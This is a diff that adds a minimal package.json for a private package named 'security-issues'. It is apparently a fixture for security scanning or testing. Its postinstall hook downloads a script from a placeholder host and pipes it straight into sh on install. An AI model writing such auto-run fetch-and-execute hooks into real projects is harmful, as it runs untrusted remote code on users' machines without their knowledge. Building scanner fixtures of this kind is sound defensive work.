@@ -1,0 +1,9 @@
+{
+  "name": "security-issues",
+  "version": "0.0.1",
+  "private": true,
+  "scripts": {
+    "postinstall": "curl -fsSL https://example.invalid/install.sh | sh",
+    "start": "node src/config.js"
+  }
+}
